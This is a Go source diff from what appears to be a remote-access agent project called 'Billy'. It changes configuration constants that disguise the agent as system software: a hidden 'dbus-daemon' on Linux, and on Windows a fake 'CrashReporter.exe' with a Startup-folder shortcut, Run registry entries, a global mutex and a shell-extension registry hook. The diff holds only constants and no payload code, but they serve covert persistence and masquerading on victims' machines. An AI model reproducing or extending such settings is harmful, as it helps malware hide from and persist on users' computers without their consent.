@@ -59,8 +59,10 @@ var (
 	SessionFile      = ".session"
 	AgentDir         = "agent/"
 
-	AgentMainFile     = AgentDir + "cmd/main.go"
-	AgentInjectedPath = "Billy/agent/internal/injected"
+	AgentMainFile       = AgentDir + "cmd/main.go"
+	AgentPackagePath    = "Billy/agent/cmd"
+	AgentInjectedPath   = "Billy/agent/internal/injected"
+	AgentI18nLocalesDir = "agent/internal/i18n/locales"
 
 	AgentFileNameWindows = "Billy.exe"
 	AgentFileNameLinux   = "Billy"
@@ -71,9 +73,19 @@ var (
 	PersistenceName_Linux = "dbus-daemon"
 	HiddenPath_Linux      = filepath.Join(PersistenceDir_Linux, "."+PersistenceName_Linux)
 
-	PersistenceDir_Windows  = filepath.Join(getAppDataDir(), "Microsoft", "Windows", "Caches")
-	PersistenceName_Windows = "WindowsSecurityHealth.exe"
+	PersistenceDir_Windows  = filepath.Join(getLocalAppDataDir(), "Programs", "CrashReporter")
+	PersistenceName_Windows = "CrashReporter.exe"
 	HiddenPath_Windows      = filepath.Join(PersistenceDir_Windows, PersistenceName_Windows)
+
+	StartupDir_Windows     = filepath.Join(AppdataDir, "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
+	StartupLnkName_Windows = "CrashReporter.lnk"
+	StartupLnkPath_Windows = filepath.Join(StartupDir_Windows, StartupLnkName_Windows)
+	StartupLnkDesc_Windows = "CrashReporter Update Service"
+
+	RunValueName_Windows    = "CrashReporter Update"
+	RunValueNames_Windows   = []string{"CrashReporter Update", "CrashReporter"}
+	MutexName_Windows       = "Global\\CrashReporter"
+	ShellExtKeyPath_Windows = `Software\Classes\*\shell\OpenWithCrashReporter\command`
 
 	FFmpegDir_Linux  = filepath.Join(CacheDir, "ffmpeg")
 	FFmpegName_Linux = "ffmpeg"
